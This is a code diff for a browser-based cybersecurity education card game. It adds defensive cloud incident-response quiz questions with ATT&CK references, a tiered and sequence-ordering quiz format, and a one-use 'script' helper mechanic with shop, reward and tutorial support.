+  why:'Closing the door does not undo two weeks of downloads (ATT&CK T1530). The access logs tell you what left, which drives breach notification decisions. Deleting the bucket can destroy that evidence.'},
+ {tier:'c',fmt:'mc',kind:'artifact',t:'Lights out',q:'Your cloud audit log shows this event. What is the right response?',
+  code:'eventName:  StopLogging\nregion:     ap-southeast-2\nuser:       svc-deploy (access key AKIA...7Q)\ntime:       03:12 UTC',
+  o:['Treat it as active compromise: re-enable logging, disable that key, and investigate its recent actions','Re-enable logging and record it in the change log','Ask the deployment team about it at the morning standup','Ignore it, since that region is not used for production'],
+  why:'Disabling logging is defense evasion (ATT&CK T1562.008) and often the first move before something worse. Unused regions are popular places to hide resources. Act immediately.'},
+ {tier:'c',fmt:'mc',kind:'triage',t:'Cloud alert storm',q:'Four cloud alerts fire within minutes. Which comes first?',
+  o:['A new access key was created for the root account','Billing forecast is 20% above last month','A developer launched a large VM in the test project','A storage bucket was tagged with the wrong cost center'],
+  why:'Root access keys are the master key to the account and should almost never exist (ATT&CK T1098.001). Billing spikes and big VMs can be related, but root key creation is the clearest sign of compromise.'},
+ {tier:'c',fmt:'order',t:'Leaked cloud key',q:'An access key was found in a public code repository. Tap the steps in order.',
+  o:['Disable or delete the exposed key','Review audit logs for everything that key did','Remove any resources or permissions the attacker created','Remove the secret from the repo history and add secret scanning'],
+  why:'Kill the key first, since automated scanners find leaked keys within minutes. Then find out what it did, undo it, and fix the root cause so the next secret never reaches a repo.'}
 ];
 
 // ---------- handles (parody hacker handles) ----------
@@ -935,11 +1107,11 @@ const themeEnemies=()=>{const t=TH();const acts=Object.values(t.acts||{});return
 // ---------- run ----------
 function newRun(seed,daily,tlv){
   G=null;C=null;applyTheme(THEME_ID);seedRng(seed);
-  G={seed,daily,theme:THEME_ID,diff:DIFF,act:1,length:(daily||THEME_ID==='home')?'quick':LEN,tl:DIFF==='relaxed'?0:(tlv||0),risks:[],flags:{},pending:{},usedRisks:[],floor:0,hp:70,maxHp:70,budget:60,deck:TH().starter.map(id=>({id,up:false})),relics:['incident_log'],map:null,pos:null,visited:[],screen:'map',usedEvents:[],lastEnc:'',stats:{kills:0,cards:0,dmgTaken:0,seen:[],correct:0,asked:0}};
+  G={seed,daily,theme:THEME_ID,diff:DIFF,act:1,length:(daily||THEME_ID==='home')?'quick':LEN,tl:DIFF==='relaxed'?0:(tlv||0),risks:[],flags:{},pending:{},usedRisks:[],pots:[],floor:0,hp:70,maxHp:70,budget:60,deck:TH().starter.map(id=>({id,up:false})),relics:['incident_log'],map:null,pos:null,visited:[],screen:'map',usedEvents:[],lastEnc:'',stats:{kills:0,cards:0,dmgTaken:0,seen:[],correct:0,asked:0}};
   if(tl(3))G.deck.push({id:TH().legacy,up:false});
   if(G.diff==='relaxed'){G.maxHp=85;G.hp=85;}
   if(tl(9)){G.maxHp=60;G.hp=60;}
-  G.map=genMap();G.mentor=null;G.checked={};G.mentorChoices=shuffle([...TH().mentors]).slice(0,3);G.screen='mentor';render();
+  G.map=genMap();G.mentor=null;G.checked={};G.mentorChoices=shuffle([...TH().mentors]).slice(0,3);G.pots.push(rollPot());G.potGlow=true;G.screen='mentor';render();
 }
 function startAct(n){G.act=n;G.floor=0;G.pos=null;G.visited=[];G.checked={};G.lastEnc='';G.actReward=null;applyTheme(THEME_ID);G.map=genMap();G.screen='map';render();toast(`🎮 Act ${n}: ${TA().name||''}`,2500);}
 function advance(){if(G&&G.screen==='actclear')return startAct(G.actReward.act+1);G.floor++;if(G.mentor&&(G.floor===3||G.floor===6)&&!G.checked[G.floor]){G.checked[G.floor]=true;G.screen='checkin';}else G.screen='map';render();}
@@ -950,9 +1122,14 @@ function chooseNode(id){
   if(t==='fight'){const z=Math.min(2,zoneIdx(G.floor));let e,g=0;do{e=pick(TA().enc[z]);}while(e.join()===G.lastEnc&&g++<10);G.lastEnc=e.join();startCombat(e,'fight');}
   else if(t==='elite')startCombat([pick(TA().elites)],'elite');
   else if(t==='boss')startCombat([TA().boss],'boss');
-  else if(t==='event'){let a=EVENTS.map((_,i)=>i).filter(i=>!G.usedEvents.includes(i));if(!a.length)a=EVENTS.map((_,i)=>i);const i=pick(a);G.usedEvents.push(i);G.event={i,order:shuffle([0,1,2]),answered:null};G.screen='event';render();}
+  else if(t==='event'){
+    const want=(G.act||1)>1?[3,'c']:G.floor<3?[1]:G.floor<6?[2]:[3];
+    const ok=i=>{const tr=EVENTS[i].tier;return tr==null||want.includes(tr);};
+    const all=EVENTS.map((_,i)=>i);let a=all.filter(i=>ok(i)&&!G.usedEvents.includes(i));
+    if(!a.length)a=all.filter(i=>!G.usedEvents.includes(i));if(!a.length)a=all;
+    const i=pick(a);G.usedEvents.push(i);G.event={i,order:shuffle(EVENTS[i].o.map((_,k)=>k)),answered:null,seq:[]};G.screen='event';render();}
   else if(t==='shop'){const mult=(G.mentor==='ciso'?.8:1)*(G.flags.shopDiscount?.7:1);if(G.flags.shopDiscount){G.flags.shopDiscount=false;}const frozen=!!G.flags.freezeShop;G.flags.freezeShop=false;
-    G.shop={cards:rollCards(5,false).map(id=>({id,price:Math.round(priceFor(id)*mult),sold:false})),relics:shuffle(Object.keys(RELICS).filter(k=>!has(k)&&k!=='steady_aim')).slice(0,2).map(id=>({id,price:Math.round((120+ri(41))*mult),sold:false})),removePrice:Math.round(60*mult),removed:frozen,frozen,mentor:null};
+    G.shop={cards:rollCards(5,false).map(id=>({id,price:Math.round(priceFor(id)*mult),sold:false})),relics:shuffle(Object.keys(RELICS).filter(k=>!has(k)&&k!=='steady_aim')).slice(0,2).map(id=>({id,price:Math.round((120+ri(41))*mult),sold:false})),removePrice:Math.round(60*mult),removed:frozen,frozen,mentor:null,pots:[rollPot(),rollPot()].map(k=>({k,price:Math.round((SCRIPTS[k].rare?70:45+ri(15))*mult),sold:false}))};
     const mp=G.mentor&&MENTORS[G.mentor].pick;
     if(mp&&!(mp.kind==='relic'&&has(mp.id)))G.shop.mentor={...mp,price:Math.round((mp.kind==='card'?priceFor(mp.id):140)*.75*mult),sold:false};
     G.screen='shop';render();}
@@ -1008,7 +1185,7 @@ function tutSteps(){
    {hl:'.pickpanel',done:()=>G&&G.screen==='map',text:`You won! After each fight you <b>pick a card</b> to add to your deck, so your deck grows stronger as you go. Tap a card (or Skip), then Continue.`},
    {hl:'.netmap',next:true,text:`This is the <b>map</b>. You climb from the bottom to the boss at the top, choosing your own path. Glowing stops are where you can go next. Tap any stop to see what it is.`},
    {hl:'.nothing',next:true,text:`One more thing. On the title screen you choose three things.<br><b>Experience level:</b> 🌱 New to Security (everyday scams, plain words), 🧭 Security Savvy (home and work threats, real security names) or 🛡️ Security Pro (the full technical game).<br><b>Difficulty:</b> 😌 Relaxed gives you a coach and extra help. ⚔️ Standard is the full challenge, and winning unlocks harder Threat Levels.<br><b>Run length:</b> ⚡ Quick Shift is one map, about 15 minutes. 🎮 Full Campaign is several maps in a row, each with its own boss.`},
-   {hl:'.hud',next:true,nextLabel:'Finish tutorial ✔',text:`Along the way: ${NODE.event.icon} <b>${NODE.event.name}</b> stops ask real-world questions, ${NODE.shop.icon} <b>${NODE.shop.name}</b> stops sell cards, ${NODE.rest.icon} <b>${NODE.rest.name}</b> stops heal you, and ${NODE.risk.icon} <b>${NODE.risk.name}</b> stops are tricky decisions. You'll also pick a mentor for a head start. Tap ⏸ any time to save and quit. That's all you need. Have fun!`}
+   {hl:'.hud',next:true,nextLabel:'Finish tutorial ✔',text:`Along the way: ${NODE.event.icon} <b>${NODE.event.name}</b> stops ask real-world questions, ${NODE.shop.icon} <b>${NODE.shop.name}</b> stops sell cards, ${NODE.rest.icon} <b>${NODE.rest.name}</b> stops heal you, and ${NODE.risk.icon} <b>${NODE.risk.name}</b> stops are tricky decisions. You'll also pick a mentor for a head start, and the 🧪 icons in the top bar are one-use helpers you can tap in a pinch. Tap ⏸ any time to save and quit. That's all you need. Have fun!`}
   ];
 }
 function startTutorial(){
@@ -1167,7 +1344,7 @@ function endCombat(){
   if(kind==='boss'){
     if(G.length==='campaign'&&(G.act||1)<MAX_ACT&&TH().acts&&TH().acts[(G.act||1)+1]){
       const h=Math.round((G.maxHp-G.hp)*.6);G.hp+=h;const rel=rollRelic();if(rel)gainRelic(rel);
-      G.actReward={act:G.act||1,heal:h,relic:rel,cards:rollRares(3),taken:false,aar:buildAAR()};
+      G.actReward={act:G.act||1,heal:h,relic:rel,cards:rollRares(3),taken:false,aar:buildAAR(),pot:rollPot()};
       C=null;G.screen='actclear';sfx('victory');render();return;}
     C=null;return finish(true);}
   let gold=kind==='elite'?30+ri(11):12+ri(9);if(kind==='fight'&&tl(6))gold=Math.round(gold*.75);G.budget+=gold;
@@ -1176,7 +1353,7 @@ function endCombat(){
   let cards=rollCards(3,kind==='elite'),trophy=null,unlocked=null;
   if(kind==='elite'){const el=C.enemies.find(e=>TROPHY[e.id]);if(el){trophy=TROPHY[el.id];cards=[trophy,...rollRares(2)];
     if(!UNLOCKS.includes(trophy)){UNLOCKS.push(trophy);saveProfiles();unlocked=trophy;}}}
-  G.reward={gold,relic,foes,cards,trophy,unlocked,taken:false,aar:buildAAR()};
+  G.reward={gold,relic,foes,cards,trophy,unlocked,taken:false,aar:buildAAR(),pot:(kind==='elite'||rand()<.4)?rollPot():null};
   C=null;G.screen='reward';render();
 }
 let LAST=null;
@@ -1210,6 +1387,7 @@ function hud(){
   return `<div class="hud"><div class="brand wide">DWELL<span>TIME</span></div>
   <div class="stat">❤️ <b>${G.hp}</b>/${G.maxHp}</div><div class="stat">💰 <b>${G.budget}</b></div>
   <div class="stat">🧭 ${G.length==='campaign'?`Act ${G.act||1} · `:''}${ZONES[zoneIdx(Math.min(G.floor,9))]} · ${Math.min(G.floor+1,10)}/10</div>
+  ${potSlots()}
   ${G.mentor?`<span class="relic" data-act="mentorInfo" title="Mentor">${MENTORS[G.mentor].icon}</span>`:''}<div>${G.relics.map(r=>`<span class="relic" data-act="relic" data-arg="${r}" title="${esc(RELICS[r].name)}">${RELICS[r].icon}</span>`).join('')}</div>
   ${G.diff==='relaxed'?'<span class="tlchip relaxchip" title="Relaxed difficulty">😌</span>':''}
   <span class="relic" data-act="register" title="Risk Register">📒${G.risks.filter(r=>r.approved).length?`<sup class="rc">${G.risks.filter(r=>r.approved).length}</sup>`:''}</span>
@@ -1244,6 +1422,8 @@ function coachInfo(){
     C.hand.forEach((c,i)=>{const d=CARDS[c.id];if(playable(c)&&(d.tags||[]).some(t=>m.counter.includes(t))){if(!out.hint)out.hint=`💡 Coach: play <b>${d.name}</b> to stop ${e.name}'s “${m.n}”.`;out.cards.add(i);}});}
   if(!out.hint){const j=C.hand.findIndex(c=>CARDS[c.id].type==='status');const a=C.hand.findIndex(c=>CARDS[c.id].tags&&CARDS[c.id].tags.includes('awareness')&&playable(c)&&CARDS[c.id].type==='skill');
     if(j>=0&&a>=0){out.cards.add(a);out.hint=`💡 Coach: junk in your hand will hurt at end of turn. <b>${CARDS[C.hand[a].id].name}</b> clears it.`;}}
+  if(!out.hint&&G.pots.length){for(const e of alive()){const m=e.intent;if(!m||!m.counter||counterState(m)!=='none')continue;
+    const pi=G.pots.findIndex(k=>k==='copilot'||k==='nanites');if(pi>=0){out.hint=`💡 Coach: no card in your hand stops ${e.name}'s “${m.n}”. Tap your ${potIcon(G.pots[pi])} <b>${potName(G.pots[pi])}</b> ${potWord().toLowerCase()} to handle it.`;out.pot=pi;}break;}}
   if(!out.hint&&C.turn===1&&C.energy===C.maxEnergy)out.hint='💡 Coach: the icons above each threat show its next move. Shield up before big hits, and tap a threat to learn about it.';
   return out;
 }
@@ -1263,7 +1443,8 @@ function renderCombat(){
    <div class="foes">${foes}</div></div>
   ${co.hint?`<div class="coachline">${co.hint}</div>`:''}
   <div class="log mono">${C.log.slice(-2).map(l=>`<div>${l}</div>`).join('')}</div>
-  <div class="tray"><div class="energy"><div class="orb">${C.energy}/${C.maxEnergy}</div><div class="lbl">Compute</div></div>
+  <div class="tray"><div class="energy"><div class="orb">${C.energy}/${C.maxEnergy}</div><div class="lbl">Compute</div>
+   ${G.pots.length?`<div class="traypots ${G.potGlow?'glow':''}"><div class="lbl">${potWord()}s</div><div class="tpr">${G.pots.map((k,i)=>`<button class="tpot ${co.pot===i?'coach':''}" data-act="pot" data-arg="${i}" title="${esc(potName(k))}: ${esc(potDesc(k))}">${potIcon(k)}</button>`).join('')}</div></div>`:''}</div>
    <div class="hand ${C.hand.length>6?'tight':''}">${C.hand.map((c,i)=>cardHTML(c,{act:'card',arg:i,cls:(C.selected===i?'sel ':'')+(playable(c)?'':'na')+(co.cards.has(i)?' coach':'')})).join('')}</div>
    <div class="side"><button class="end" data-act="endTurn" ${C.busy?'disabled':''}>End Turn</button>
    <div class="piles mono">Draw ${C.draw.length} · Discard ${C.discard.length}${C.exhaust.length?` · Gone ${C.exhaust.length}`:''}</div></div></div>
@@ -1353,6 +1534,7 @@ function renderActClear(){
   const r=G.actReward,next=TH().acts[r.act+1];
   return hud()+`<div class="screen"><div class="logo" style="font-size:clamp(34px,6vw,60px)">ACT ${r.act} CLEAR</div><p>${TA().win}</p>
   <div>${r.heal?`❤️ Restored ${r.heal} Integrity`:'❤️ Already at full Integrity'}${r.relic?` · New tool: ${RELICS[r.relic].icon} <b>${RELICS[r.relic].name}</b>: ${RELICS[r.relic].desc}`:''}</div>
+  ${potOffer(r,'🧪 Boss loot:')}
   ${pickHTML(r,'Boss reward: pick a rare card')}
   <div class="unlock">Next up: <b>Act ${r.act+1} · ${next.name}</b>. ${next.mapIntro}</div>
   ${aarHTML(r.aar,'After-Action Review')}</div>`;
@@ -1360,18 +1542,40 @@ function renderActClear(){
 function renderReward(){
   const r=G.reward;
   return hud()+`<div class="screen"><h2>Threat Neutralized</h2>
+  ${potOffer(r,'🧪 Found:')}
   <div>💰 +${r.gold} Budget${r.relic?` · New tool: ${RELICS[r.relic].icon} <b>${RELICS[r.relic].name}</b>: ${RELICS[r.relic].desc}`:''}</div>
   ${r.unlocked?`<div class="unlock">🏆 <b>Unlocked: ${CARDS[r.unlocked].name}.</b> It can now show up as a rare reward in all your future runs (not Daily Breach).</div>`:''}
   ${pickHTML(r,r.trophy?'Claim the trophy, or take a rare':'Add a card to your deck')}
   ${aarHTML(r.aar,'After-Action Review')}
   <div class="debrief">${r.foes.map(id=>{const d=ENEMIES[id];return `<div class="dline"><span style="font-size:26px">${d.icon}</span><div><b>${d.name}</b> <span class="tag mono">${d.tech}</span> ${d.techName}<div class="cintel">${d.intel}</div></div></div>`;}).join('')}</div></div>`;
 }
+const tierN=ev=>ev.tier==='c'?3:(ev.tier||1);
+const TIER_LBL={1:'●○○ Fundamentals',2:'●●○ Analyst',3:'●●● Incident lead',c:'●●● Cloud'};
+const KIND_LBL={artifact:'🔍 Artifact analysis',triage:'🚨 Triage',best:'⭐ Best first move',order:'🔢 Sequence'};
 function renderEvent(){
-  const ev=EVENTS[G.event.i],a=G.event.answered;
-  return hud()+`<div class="screen"><h2>🎫 Incident Ticket: ${ev.t}</h2>
-  <div class="q"><p>${ev.q}</p></div>
-  <div class="opts">${G.event.order.map(k=>`<button ${a==null?`data-act="answer" data-arg="${k}"`:'disabled'} class="${a!=null&&k===0?'right':a===k&&k!==0?'wrong':''}">${ev.o[k]}</button>`).join('')}</div>
-  ${a==null?'<p class="legend">Right answer: +25 Budget, a card upgrade and a better card pick. Wrong answer: lose 6 Integrity, but you still pick a card.</p>':`<div class="result ${a===0?'ok':'no'}"><b>${a===0?'✅ Correct. '+G.event.msg:'❌ Not quite. -6 Integrity.'}</b><p style="color:var(--txt)">${ev.why}</p></div>${pickHTML(G.event,a===0?'Lessons learned: pick a card (better odds)':'Lessons learned: pick a card')}`}</div>`;
+  const ev=EVENTS[G.event.i],a=G.event.answered,n=tierN(ev),isOrd=ev.fmt==='order',seq=G.event.seq||[];
+  const tag=`<div class="tixtags">${ev.tier!=null?`<span class="tixt t${n}">${TIER_LBL[ev.tier]}</span>`:''}<span class="tixt">${KIND_LBL[isOrd?'order':ev.kind]||'❓ Scenario'}</span></div>`;
+  let opts;
+  if(isOrd){
+    opts=`<div class="opts">${G.event.order.map(k=>{const pos=seq.indexOf(k);const done=a!=null;const cls=done?(seq[k]===k&&pos===k?'right':pos===k?'right':'wrong'):'';
+      return `<button ${!done&&pos<0?`data-act="ordTap" data-arg="${k}"`:'disabled'} class="ordbtn ${done?(pos===k?'right':'wrong'):pos>=0?'picked':''}"><span class="ordn">${pos>=0?pos+1:''}</span>${ev.o[k]}</button>`;}).join('')}</div>
+      ${a==null&&seq.length?'<div class="row"><button data-act="ordReset">↺ Start over</button></div>':''}`;
+  }else{
+    opts=`<div class="opts">${G.event.order.map(k=>`<button ${a==null?`data-act="answer" data-arg="${k}"`:'disabled'} class="${a!=null&&k===0?'right':a===k&&k!==0?'wrong':''}">${ev.o[k]}</button>`).join('')}</div>`;
+  }
+  const gain=15+10*n,loss=3+2*n;
+  return hud()+`<div class="screen"><h2>🎫 Incident Ticket: ${ev.t}</h2>${tag}
+  <div class="q"><p>${ev.q}</p>${ev.code?`<pre class="tcode">${esc(ev.code)}</pre>`:''}</div>
+  ${opts}
+  ${a==null?`<p class="legend">Right answer: +${gain} Budget, a card upgrade and a better card pick. Wrong answer: lose ${loss} Integrity, but you still pick a card.</p>`
+   :`<div class="result ${a===0?'ok':'no'}"><b>${a===0?'✅ Correct. '+G.event.msg:`❌ Not quite. -${loss} Integrity.`}</b>${isOrd&&a!==0?`<p style="color:var(--txt)"><b>Correct order:</b> ${ev.o.map((x,i)=>`${i+1}. ${x}`).join(' → ')}</p>`:''}<p style="color:var(--txt)">${ev.why}</p></div>${pickHTML(G.event,a===0?'Lessons learned: pick a card (better odds)':'Lessons learned: pick a card')}`}</div>`;
+}
+function ticketResult(k){
+  const E=G.event,ev=EVENTS[E.i],n=tierN(ev);E.answered=k;G.stats.asked++;E.cards=rollCards(3,k===0&&n>=2);E.taken=false;
+  sfx(k===0?'correct':'wrong');
+  if(k===0){G.stats.correct++;const gain=15+10*n;G.budget+=gain;const cand=G.deck.filter(c=>!c.up&&CARDS[c.id].type!=='status');let msg=`+${gain} Budget.`;if(cand.length){const c=pick(cand);c.up=true;msg+=` ${CARDS[c.id].name} upgraded.`;}E.msg=msg;}
+  else G.hp=Math.max(1,G.hp-(3+2*n));
+  render();
 }
 function renderRest(){
   const amt=Math.floor(G.maxHp*(tl(5)?.2:.3));
@@ -1384,6 +1588,7 @@ function renderShop(){
   return hud()+`<div class="screen"><h2>🛒 Vendor Booth</h2><p>Spend your security Budget. Everything here has a sales engineer.</p>
   <div class="choices">${s.cards.map((x,i)=>`<div class="choice">${x.sold?'<div class="card status"><div class="cicon">✅</div><div class="cname">Sold</div></div>':cardHTML({id:x.id,up:false},{act:'buyCard',arg:i,cls:G.budget<x.price?'na':''})}<div class="price">${x.sold?'':'💰 '+x.price}</div></div>`).join('')}</div>
   ${s.mentor?`<h3>${MENTORS[G.mentor].icon} Mentor's Pick from ${MENTORS[G.mentor].name} · 25% off</h3><div class="choices">${s.mentor.kind==='card'?`<div class="choice">${s.mentor.sold?'<div class="card status"><div class="cicon">✅</div><div class="cname">Sold</div></div>':cardHTML({id:s.mentor.id,up:false},{act:'buyMentor',arg:0,cls:G.budget<s.mentor.price?'na':''})}<div class="price">${s.mentor.sold?'':'💰 '+s.mentor.price}</div><div class="cintel">${CARDS[s.mentor.id].intel}</div></div>`:`<button data-act="buyMentor" ${s.mentor.sold||G.budget<s.mentor.price?'disabled':''}>${RELICS[s.mentor.id].icon} ${RELICS[s.mentor.id].name} · 💰 ${s.mentor.price}<small>${RELICS[s.mentor.id].desc}</small></button>`}</div>`:''}
+  <h3>🧪 ${potWord()}s <span class="legend">(${G.pots.length}/${POT_MAX} held)</span></h3><div class="row">${s.pots.map((x,i)=>`<button data-act="buyPot" data-arg="${i}" ${x.sold||G.budget<x.price||G.pots.length>=POT_MAX?'disabled':''}>${potIcon(x.k)} ${potName(x.k)} · 💰 ${x.price}<small>${x.sold?'Sold':potDesc(x.k)}</small></button>`).join('')}</div>
   <h3>Tools</h3><div class="row">${s.relics.map((x,i)=>`<button data-act="buyRelic" data-arg="${i}" ${x.sold||G.budget<x.price?'disabled':''}>${RELICS[x.id].icon} ${RELICS[x.id].name} · 💰 ${x.price}<small>${RELICS[x.id].desc}</small></button>`).join('')}</div>
   <div class="row"><button data-act="shopRemove" ${s.removed||G.budget<s.removePrice?'disabled':''}>🗑️ Decommission a card · 💰 ${s.removePrice}<small>${s.frozen?'❄️ Blocked by the change freeze you approved':'Remove one card from your deck'}</small></button>
   <button class="primary" data-act="advance">Leave ▶</button></div></div>`;
@@ -1442,7 +1647,7 @@ function renderTitle(){
     ${best?`<div class="best mono">${esc(HANDLE)}'s best: ${best}${LAST?` · Last: ${LAST}`:''}</div>`:''}
    </div>
   </div>
-  <div class="foot">© 2026 Neil Patterson. All rights reserved. · Prototype v0.19 · <button class="linkish" data-act="legal">About &amp; Legal</button><br>MITRE ATT&amp;CK® and MITRE ATLAS™ are trademarks of The MITRE Corporation. Not affiliated with or endorsed by MITRE.</div></div>`;
+  <div class="foot">© 2026 Neil Patterson. All rights reserved. · Prototype v0.22 · <button class="linkish" data-act="legal">About &amp; Legal</button><br>MITRE ATT&amp;CK® and MITRE ATLAS™ are trademarks of The MITRE Corporation. Not affiliated with or endorsed by MITRE.</div></div>`;
 }
 function fitCards(root){
   (root||document).querySelectorAll('.card').forEach(c=>{
@@ -1453,6 +1658,16 @@ function fitCards(root){
     if(t.scrollHeight>t.clientHeight+1&&ic){ic.style.fontSize='0.9em';}
   });
 }
+function hidePotCall(){const b=document.getElementById('potcall');if(b)b.classList.add('hidden');}
+function potCall(){
+  const b=document.getElementById('potcall');if(!b)return;
+  if(!G||G.tutorial||TUT||P().potIntro||!G.pots.length||!['map','combat'].includes(G.screen)||!$modal.classList.contains('hidden')){b.classList.add('hidden');return;}
+  const el=$app.querySelector('.traypots')||$app.querySelector('.hud .pots');if(!el){b.classList.add('hidden');return;}
+  b.innerHTML=T(`<b>🧪 These are your ${potWord()}s!</b> One-use helpers for a tough spot: extra energy, shields, or a fix when you don't have the right card. Tap one to see what it does.<div class="row" style="justify-content:flex-end;margin-top:8px"><button class="primary" data-act="potIntroOk">Got it</button></div>`);
+  b.classList.remove('hidden');const r=el.getBoundingClientRect(),w=b.offsetWidth,h=b.offsetHeight;
+  let x=Math.max(8,Math.min(r.left+r.width/2-w/2,innerWidth-w-8)),y=r.bottom+10;if(y+h>innerHeight-8)y=Math.max(8,r.top-h-10);
+  b.style.left=x+'px';b.style.top=y+'px';b.classList.toggle('up',y<r.top);
+}
 let lastScreen=null,lockUntil=0;
 function render(){
   const sk=G?G.screen:'title';if(sk!==lastScreen){if(lastScreen!==null)lockUntil=now()+450;lastScreen=sk;}
@@ -1461,14 +1676,14 @@ function render(){
   else h=({map:renderMap,combat:renderCombat,reward:renderReward,event:renderEvent,rest:renderRest,shop:renderShop,end:renderEnd,mentor:renderMentorPick,checkin:renderCheckin,risk:renderRisk,actclear:renderActClear})[G.screen]();
   setMusic(musicFor());
   if(G&&!['combat','end'].includes(G.screen))saveRun();
-  $app.innerHTML=T(h);fitCards($app);tutUpdate();
+  $app.innerHTML=T(h);fitCards($app);tutUpdate();potCall();
   if(G&&G.screen==='event'&&G.event.answered!=null&&!G.event.taken){const pp=$app.querySelector('.pickpanel');if(pp&&pp.scrollIntoView)setTimeout(()=>pp.scrollIntoView({behavior:'smooth',block:'center'}),350);}
   if(G&&G.screen==='map'){const n=$app.querySelector('.dev.avail');if(n&&n.scrollIntoView)n.scrollIntoView({block:'center'});}
 }
 
 // ---------- modals ----------
 function modal(h){$modal.innerHTML=T(`<div class="mbox"><button class="x" data-act="close">✕</button>${h}</div>`);$modal.classList.remove('hidden');fitCards($modal);}
-function closeModal(){SETUP_OPEN=false;$modal.classList.add('hidden');$modal.innerHTML='';}
+function closeModal(){SETUP_OPEN=false;setTimeout(potCall,0);$modal.classList.add('hidden');$modal.innerHTML='';}
 let toastT;function toast(m,ms){m=T(m);$toast.textContent=m;$toast.classList.remove('hidden');clearTimeout(toastT);toastT=setTimeout(()=>$toast.classList.add('hidden'),ms||Math.max(1800,m.length*45));}
 function confirmNew(act){modal(`<h2>Start a new run?</h2><p style="text-align:center">You have a saved run in progress. Starting a new one will replace it.</p><div class="row"><button data-act="continueRun">⏯ Continue saved run</button><button class="danger" data-act="${act}">Start new run</button></div>`);}
 function loadProfile(){LAST=null;HANDLE=P().name;THEME_ID=P().theme||'pro';DIFF=P().diff||'standard';LEN=P().len||'quick';applyTheme(THEME_ID);TL_MAX=P().tlMax||0;TL_SEL=Math.min(P().tlSel||0,TL_MAX);UNLOCKS=P().unlocks||(P().unlocks=[]);}
@@ -1504,6 +1719,7 @@ function howto(){
   <li><b>Dwell time:</b> every 2 turns a threat moves up the kill chain (Initial Access ➜ Persistence ➜ Lateral Movement ➜ Impact) and hits harder. ⛓️ Containment knocks it back a stage. Evict threats early.</li>
   <li><b>📋 Risk Exceptions:</b> business leaders ask you to accept risk (delay a patch, exempt the CEO from MFA). Approving gives you something now and costs you later. Owning the right compensating control reduces the cost. Your 📒 Risk Register in the top bar tracks every decision.</li>
   <li><b>Threat Levels:</b> win a run to unlock the next level (up to 10). Each level adds one permanent challenge on top of the last, and multiplies your score. Pick your level on the title screen.</li>
+  <li><b>🧪 Scripts (Quick Fixes in New to Security):</b> one-use helpers shown in the top bar. You start with one, hold up to 3, and find more after fights, from elites and at the Vendor. Tap one to use it. The 🦠 Nanite Fabricator builds the exact card you need to stop a threat's next move.</li>
   <li><b>Trophies:</b> beat a 💀 Critical elite to claim its 🏆 trophy card. The first time you beat each one, its trophy is unlocked as a rare reward for all future runs.</li>
   <li><b>After-Action Review:</b> after each fight you get a grade and specific coaching on what would have helped.</li>
   <li><b>Junk cards</b> (phishing emails, fake CAPTCHAs, hijacked tools) clog your hand and hurt at end of turn. <b>Security Awareness</b> clears them.</li>
@@ -1699,13 +1915,10 @@ const A={
  take:i=>{const o=G.screen==='event'?G.event:G.screen==='actclear'?G.actReward:G.reward;if(!o||o.taken||!o.cards)return;const id=o.cards[+i];if(!id)return;sfx('select');G.deck.push({id,up:false});o.taken=true;o.takenName=CARDS[id].name;render();},
  skip:()=>{const o=G.screen==='event'?G.event:G.screen==='actclear'?G.actReward:G.reward;if(!o||o.taken)return;o.taken=true;o.takenName=null;advance();},
  advance:()=>advance(),
- answer:k=>{
-  k=+k;if(G.event.answered!=null)return;G.event.answered=k;G.stats.asked++;G.event.cards=rollCards(3,k===0);G.event.taken=false;
-  sfx(k===0?'correct':'wrong');
-  if(k===0){G.stats.correct++;G.budget+=25;const cand=G.deck.filter(c=>!c.up&&CARDS[c.id].type!=='status');let msg='+25 Budget.';if(cand.length){const c=pick(cand);c.up=true;msg+=` ${CARDS[c.id].name} upgraded.`;}G.event.msg=msg;}
-  else G.hp=Math.max(1,G.hp-6);
-  render();
- },
+ answer:k=>{k=+k;if(!G.event||G.event.answered!=null)return;ticketResult(k===0?0:k);},
+ ordTap:k=>{k=+k;const E=G.event;if(!E||E.answered!=null||E.seq.includes(k))return;E.seq.push(k);sfx('click');
+   if(E.seq.length===EVENTS[E.i].o.length)ticketResult(E.seq.every((x,i)=>x===i)?0:1);else render();},
+ ordReset:()=>{if(G.event&&G.event.answered==null){G.event.seq=[];render();}},
  restHeal:()=>{sfx('heal');G.flags.freezeRest=false;G.hp=Math.min(G.maxHp,G.hp+Math.floor(G.maxHp*(tl(5)?.2:.3)));advance();},
  restUp:()=>{if(G.flags.freezeRest)return;openDeck('upgrade');},
  shopRemove:()=>openDeck('remove'),
@@ -1730,6 +1943,13 @@ const A={
  mentorInfo:()=>{const m=MENTORS[G.mentor];toast(`${m.icon} ${mentorName(G.mentor)}: "${pick(m.tips)}"`);},
  checkin:k=>{if(G.screen!=='checkin')return;let msg;if(+k===0){G.hp=Math.min(G.maxHp,G.hp+12);msg='Restored 12 Integrity.';sfx('heal');}else{msg=MENTORS[G.mentor].boon.fn();sfx('power');}toast(msg);G.screen='map';render();},
  buyMentor:()=>{const x=G.shop.mentor;if(!x||x.sold)return;if(G.budget<x.price)return toast('Not enough Budget');sfx('coin');G.budget-=x.price;x.sold=true;if(x.kind==='card')G.deck.push({id:x.id,up:false});else gainRelic(x.id);render();},
+ potHelp:()=>toast(`${potWord()}s are one-use helpers (up to ${POT_MAX}). Tap one to see what it does and use it.`,3500),
+ potIntroOk:()=>{P().potIntro=true;saveProfiles();hidePotCall();},
+ pot:i=>{G.potGlow=false;if(!P().potIntro){P().potIntro=true;saveProfiles();}hidePotCall();potModal(+i);},
+ potUse:i=>{i=+i;const k=G.pots[i];if(!k)return;const S=SCRIPTS[k];if(S.combat&&!(G.screen==='combat'&&C&&!C.busy&&!C.over))return;G.pots.splice(i,1);closeModal();const msg=S.use();if(k!=='heal')sfx('power');toast(msg,2500);if(C)log(`${potIcon(k)} Used ${potName(k)}.`);if(C&&checkWin())return;render();},
+ potDrop:i=>{G.pots.splice(+i,1);closeModal();render();},
+ potTake:()=>{const o=G.screen==='actclear'?G.actReward:G.reward;if(!o||!o.pot||o.potTaken)return;if(addPot(o.pot)){o.potTaken=true;sfx('select');render();}},
+ buyPot:i=>{const x=G.shop.pots[+i];if(!x||x.sold||G.budget<x.price||G.pots.length>=POT_MAX)return;sfx('coin');G.budget-=x.price;x.sold=true;addPot(x.k);render();},
  buyCard:i=>{const x=G.shop.cards[+i];if(x.sold)return;if(G.budget<x.price)return toast('Not enough Budget');sfx('coin');G.budget-=x.price;x.sold=true;G.deck.push({id:x.id,up:false});render();},
